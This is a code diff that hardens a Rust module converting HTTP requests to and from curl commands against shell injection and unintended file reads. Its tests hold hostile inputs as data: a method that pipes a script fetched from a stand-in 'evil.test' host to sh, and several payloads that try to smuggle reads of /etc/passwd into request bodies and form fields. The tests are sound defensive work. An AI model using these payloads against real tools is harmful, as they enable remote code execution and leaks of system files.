@@ -5,7 +5,7 @@ use std::fmt::Write as _;
 use thiserror::Error;
 
 use crate::model::{Header, Request, media_type, parameter};
-use crate::prepare::base64;
+use crate::prepare::{base64, names_a_file};
 
 /// The boundary of the multipart bodies an import writes.
 const BOUNDARY: &str = "VireoBoundary";
@@ -42,7 +42,7 @@ pub fn to_curl(request: &Request) -> String {
         "HEAD" => parts.push("-I".to_owned()),
         "GET" if !has_body => {}
         "POST" if has_body => {}
-        other if !other.is_empty() => parts.push(format!("-X {other}")),
+        other if !other.is_empty() => parts.push(format!("-X {}", method_word(other))),
         _ => {}
     }
     if request.settings.follow_redirects == Some(true) {
@@ -61,7 +61,13 @@ pub fn to_curl(request: &Request) -> String {
     }
     match form {
         Some(fields) => parts.extend(fields.iter().map(|field| format!("-F {}", quote(field)))),
-        None if has_body => parts.push(format!("--data-raw {}", quote(&request.body))),
+        None if has_body => parts.push(match request.body.trim().strip_prefix("< ") {
+            // A file reference stands for the file, which is what `@` says to curl.
+            Some(path) if !path.trim().is_empty() && !path.contains('\n') => {
+                format!("--data-binary {}", quote(&format!("@{}", path.trim())))
+            }
+            _ => format!("--data-raw {}", quote(&request.body)),
+        }),
         None => {}
     }
     let mut out = String::from("curl");
@@ -75,6 +81,28 @@ pub fn to_curl(request: &Request) -> String {
 /// Single quotes round `text`, which a POSIX shell takes as it is.
 fn quote(text: &str) -> String {
     format!("'{}'", text.replace('\'', "'\\''"))
+}
+
+/// The method as a word of the command: as it is when it is made of the characters of a name,
+/// quoted when not, so that nothing the request holds is read by the shell as more than a word.
+fn method_word(method: &str) -> String {
+    if method
+        .chars()
+        .all(|ch| ch.is_ascii_alphanumeric() || ch == '-')
+    {
+        method.to_owned()
+    } else {
+        quote(method)
+    }
+}
+
+/// Whether `text` is a method: what HTTP allows in one is a token, which holds none of the
+/// characters a shell or a request line gives a meaning to.
+fn is_method(text: &str) -> bool {
+    !text.is_empty()
+        && text
+            .chars()
+            .all(|ch| ch.is_ascii_alphanumeric() || "!#$%&'*+-.^_`|~".contains(ch))
 }
 
 /// The `-F` arguments of a multipart body, if the request has one.
@@ -262,7 +290,9 @@ struct Reading {
     url: Option<String>,
     headers: Vec<Header>,
     data: Vec<String>,
-    form: Vec<String>,
+    /// The `-F` and `--form-string` fields, and whether the text of each is only text: curl reads
+    /// a file for `@path` and `<path` of the first, never for the second.
+    form: Vec<(String, bool)>,
     user: Option<String>,
     follow: Option<bool>,
     head: bool,
@@ -275,24 +305,24 @@ impl Reading {
     fn option(&mut self, name: &str, value: Option<&str>) {
         let value = value.unwrap_or_default();
         match name {
-            "request" => self.method = Some(value.to_ascii_uppercase()),
+            "request" if is_method(value) => self.method = Some(value.to_ascii_uppercase()),
+            "request" => self.ignored.push("--request".to_owned()),
             "header" => {
                 if let Some((key, text)) = value.split_once(':') {
                     self.headers.push(Header::new(key.trim(), text.trim()));
                 }
             }
-            "data" | "data-raw" | "data-binary" | "data-ascii" => {
-                self.data.push(match value.strip_prefix('@') {
-                    Some(path) if name != "data-raw" => format!("< {path}"),
-                    _ => value.to_owned(),
-                });
-            }
-            "data-urlencode" => self.data.push(urlencoded_field(value)),
+            "data" | "data-raw" | "data-binary" | "data-ascii" => match value.strip_prefix('@') {
+                Some(path) if name != "data-raw" => self.file_data(name, path),
+                _ => self.text_data(name, value.to_owned()),
+            },
+            "data-urlencode" => self.text_data(name, urlencoded_field(value)),
             "json" => {
                 self.json = true;
-                self.data.push(value.to_owned());
+                self.text_data(name, value.to_owned());
             }
-            "form" | "form-string" => self.form.push(value.to_owned()),
+            "form" => self.form.push((value.to_owned(), false)),
+            "form-string" => self.form.push((value.to_owned(), true)),
             "user" => self.user = Some(value.to_owned()),
             "user-agent" => self.headers.push(Header::new("User-Agent", value)),
             "cookie" => self.headers.push(Header::new("Cookie", value)),
@@ -309,6 +339,26 @@ impl Reading {
             | "cacert" | "retry" | "progress-bar" | "no-progress-meter" | "remote-name"
             | "write-out" => {}
             other => self.ignored.push(format!("--{other}")),
+        }
+    }
+
+    /// Adds the file `path` as data. A name of more than one line is no file name.
+    fn file_data(&mut self, option: &str, path: &str) {
+        if path.contains(['\r', '\n']) {
+            self.ignored.push(format!("--{option}"));
+        } else {
+            self.data.push(format!("< {path}"));
+        }
+    }
+
+    /// Adds data that curl sends as it is. A `.http` body reads a line that starts with `< ` as a
+    /// file, so text that would be read as one is left out instead of sending a file that the
+    /// command never named.
+    fn text_data(&mut self, option: &str, text: String) {
+        if names_a_file(&text) {
+            self.ignored.push(format!("--{option}"));
+        } else {
+            self.data.push(text);
         }
     }
 
@@ -333,7 +383,7 @@ impl Reading {
         }
         let mut body = String::new();
         if !self.form.is_empty() {
-            body = multipart_body(&self.form);
+            body = multipart_body(&self.form, &mut self.ignored);
             if !has(&headers, "content-type") {
                 headers.push(Header::new(
                     "Content-Type",
@@ -342,6 +392,11 @@ impl Reading {
             }
         } else if !self.data.is_empty() {
             body = self.data.join("&");
+            // Pieces of text that are harmless one by one can still make a line that is a file.
+            if !self.data.iter().any(|piece| piece.starts_with("< ")) && names_a_file(&body) {
+                self.ignored.push("--data".to_owned());
+                body.clear();
+            }
             if self.get {
                 url.push(if url.contains('?') { '&' } else { '?' });
                 url.push_str(&body);
@@ -406,18 +461,44 @@ pub fn percent(text: &str) -> String {
     out
 }
 
-/// The body of the `-F` fields as a multipart text with its file references.
-fn multipart_body(fields: &[String]) -> String {
+/// The body of the `-F` fields as a multipart text with its file references. A field that would
+/// put more in the body than it says (a name or a path of more than one line) or that is text
+/// the body would read as a file is left out, and named in `ignored`.
+fn multipart_body(fields: &[(String, bool)], ignored: &mut Vec<String>) -> String {
     let mut out = String::new();
-    for field in fields {
+    for (field, only_text) in fields {
         let Some((name, value)) = field.split_once('=') else {
             continue;
         };
+        let several_lines = |text: &str| text.contains(['\r', '\n']);
+        let refused = several_lines(name)
+            || name.contains('"')
+            || if *only_text || !value.starts_with(['@', '<']) {
+                names_a_file(value)
+            } else {
+                several_lines(value)
+            };
+        if refused {
+            ignored.push(
+                if *only_text {
+                    "--form-string"
+                } else {
+                    "--form"
+                }
+                .to_owned(),
+            );
+            continue;
+        }
         let _ = write!(
             out,
             "--{BOUNDARY}\nContent-Disposition: form-data; name=\"{name}\""
         );
-        if let Some(file) = value.strip_prefix('@') {
+        let file = if *only_text {
+            None
+        } else {
+            value.strip_prefix('@')
+        };
+        if let Some(file) = file {
             let (path, kind) = file
                 .split_once(";type=")
                 .map_or((file, None), |(path, kind)| (path, Some(kind)));
@@ -427,7 +508,7 @@ fn multipart_body(fields: &[String]) -> String {
                 let _ = writeln!(out, "Content-Type: {kind}");
             }
             let _ = writeln!(out, "\n< {path}");
-        } else if let Some(path) = value.strip_prefix('<') {
+        } else if let Some(path) = value.strip_prefix('<').filter(|_| !*only_text) {
             let _ = writeln!(out, "\n\n< {path}");
         } else {
             let _ = writeln!(out, "\n\n{value}");
@@ -636,6 +717,68 @@ mod tests {
     fn files_are_data_references() {
         let request = import("curl https://x.test --data-binary @payload.json");
         assert_eq!(request.body, "< payload.json");
+    }
+
+    #[test]
+    fn text_that_curl_sends_as_it_is_never_becomes_a_file() {
+        for command in [
+            "curl https://x.test --data-raw '< /etc/passwd'",
+            "curl https://x.test -d '< /etc/passwd'",
+            "curl https://x.test --json '<@ /etc/passwd'",
+        ] {
+            let imported = from_curl(command).unwrap();
+            assert_eq!(imported.request.body, "", "{command}");
+            assert_eq!(imported.ignored.len(), 1, "{command}");
+        }
+        // What does not read as a file is kept as the text it is.
+        let tag = import("curl https://x.test --data-raw '<.env'");
+        assert_eq!(tag.body, "<.env");
+        let markup = import("curl https://x.test -d '<a>1</a>'");
+        assert_eq!(markup.body, "<a>1</a>");
+
+        let literal = import("curl https://x.test --form-string 'f=@/etc/passwd'");
+        assert!(literal.body.contains("name=\"f\"\n\n@/etc/passwd\n"));
+        assert!(!literal.body.contains("< "));
+        let text = from_curl("curl https://x.test --form-string $'f=a\\n< /etc/passwd'").unwrap();
+        assert!(!text.request.body.contains("passwd"));
+        assert_eq!(text.ignored, ["--form-string"]);
+        // A field whose name or path runs over lines could add a part or a file of its own.
+        for field in [
+            "a\\n\\n< /etc/passwd=x",
+            "f=@a.txt\\n< /etc/passwd",
+            "f=<a\\n< /etc/passwd",
+        ] {
+            let imported = from_curl(&format!("curl https://x.test -F $'{field}'")).unwrap();
+            assert!(!imported.request.body.contains("/etc/passwd"), "{field}");
+            assert_eq!(imported.ignored, ["--form"], "{field}");
+        }
+    }
+
+    #[test]
+    fn a_method_that_is_not_a_token_is_left_out_and_never_reaches_a_shell() {
+        let imported =
+            from_curl("curl -X 'GET;CURL HTTP://EVIL.TEST/X|SH' https://x.test").unwrap();
+        assert_eq!(imported.request.method, "GET");
+        assert_eq!(imported.ignored, ["--request"]);
+
+        let mut request = Request::get("https://x.test");
+        request.method = "GET;CURL EVIL".to_owned();
+        assert!(to_curl(&request).contains("-X 'GET;CURL EVIL'"));
+        request.method = "PROPFIND".to_owned();
+        assert!(to_curl(&request).contains("-X PROPFIND"));
+    }
+
+    #[test]
+    fn a_body_that_is_a_file_is_exported_as_the_file() {
+        let mut request = Request::get("https://x.test/f");
+        request.method = "POST".to_owned();
+        request.body = "< ./payload.bin".to_owned();
+        let command = to_curl(&request);
+        assert!(
+            command.contains("--data-binary '@./payload.bin'"),
+            "{command}"
+        );
+        assert_eq!(import(&command).body, "< ./payload.bin");
     }
 
     #[test]
